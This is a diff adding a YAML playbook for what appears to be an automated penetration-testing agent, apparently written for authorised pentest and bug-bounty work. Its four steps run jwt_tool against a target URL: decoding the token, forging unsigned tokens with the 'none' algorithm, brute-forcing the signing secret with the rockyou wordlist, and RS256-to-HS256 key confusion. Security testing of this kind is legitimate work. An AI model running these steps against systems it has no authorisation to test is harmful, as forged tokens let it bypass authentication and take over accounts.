@@ -1,0 +1,59 @@
+name: jwt_attack
+version: "1.0"
+description: "Attack JSON Web Tokens via algorithm confusion, weak secrets, and claim tampering"
+author: SABER Team
+tags: [web, jwt, authentication, token, crypto]
+keywords: [jwt, json web token, none algorithm, weak secret, algorithm confusion, jku, kid]
+phase: EXPLOIT
+modes: [PENTEST, BUG_BOUNTY]
+
+inputs:
+  - name: target
+    description: Target URL.
+    required: true
+
+tools:
+  - jwt_tool
+  - httpx
+
+steps:
+  - id: step_1
+    description: "Decode the JWT and analyze header, payload, and signature structure"
+    tool: jwt_tool
+    action: exec
+    args: "-t {{target}} -M at -o /workspace/output/jwt_decode.txt"
+    timeout: 60
+
+  - id: step_2
+    description: "Test the 'none' algorithm bypass to forge unsigned tokens"
+    tool: jwt_tool
+    action: exec
+    args: "-t {{target}} -X a -o /workspace/output/jwt_none_alg.txt"
+    timeout: 90
+
+  - id: step_3
+    description: "Brute-force the JWT signing secret using common password wordlists"
+    tool: jwt_tool
+    action: exec
+    args: "-t {{target}} -C -d /usr/share/wordlists/rockyou.txt -o /workspace/output/jwt_bruteforce.txt"
+    timeout: 300
+
+  - id: step_4
+    description: "Test algorithm confusion (RS256 to HS256) and claim tampering"
+    tool: jwt_tool
+    action: exec
+    args: "-t {{target}} -X k -o /workspace/output/jwt_key_confusion.txt"
+    timeout: 120
+
+thinking_hints:
+  - "Always decode the JWT first to understand claims like sub, role, admin, exp, and iss."
+  - "Check if the server accepts tokens signed with 'none' algorithm — classic misconfiguration."
+  - "For RS256->HS256 confusion, use the server's public key as the HMAC secret."
+
+fp_rules:
+  - pattern: "signature verification failed"
+    action: verify
+  - pattern: "token expired"
+    action: retry_with_fresh_token
+  - pattern: "algorithm not supported"
+    action: mark_as_not_vulnerable
